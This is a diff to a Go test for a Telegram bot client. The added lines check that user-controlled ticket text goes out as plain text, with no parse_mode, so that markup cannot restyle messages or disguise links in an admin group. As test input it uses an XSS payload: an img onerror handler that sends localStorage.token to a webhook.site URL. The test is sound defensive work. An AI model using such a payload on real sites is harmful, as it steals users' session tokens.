@@ -44,6 +44,18 @@ func TestTelegramSendMessageRequest(t *testing.T) {
 	if gotBody["chat_id"] != float64(42) || gotBody["text"] != "hello" || gotBody["disable_web_page_preview"] != true {
 		t.Fatalf("body %+v", gotBody)
 	}
+	// 用户可控的正文原样当纯文本发出：不声明 parse_mode，HTML / Markdown 标记不会被 Telegram 当格式
+	// （工单主题与正文会进管理员群组；带 parse_mode 时一段 <b> 或 [x](y) 就能改变消息外观，链接还能伪装）
+	if _, ok := gotBody["parse_mode"]; ok {
+		t.Fatalf("不该带 parse_mode：%+v", gotBody)
+	}
+	evil := `<img src=x onerror="fetch('https://webhook.site/x?t='+localStorage.token)">`
+	if _, err := c.SendMessage(context.Background(), token, 42, evil); err != nil {
+		t.Fatal(err)
+	}
+	if gotBody["text"] != evil || gotBody["disable_web_page_preview"] != true {
+		t.Fatalf("正文应原样纯文本发出：%+v", gotBody)
+	}
 }
 
 func TestTelegramSetWebhookRequest(t *testing.T) {
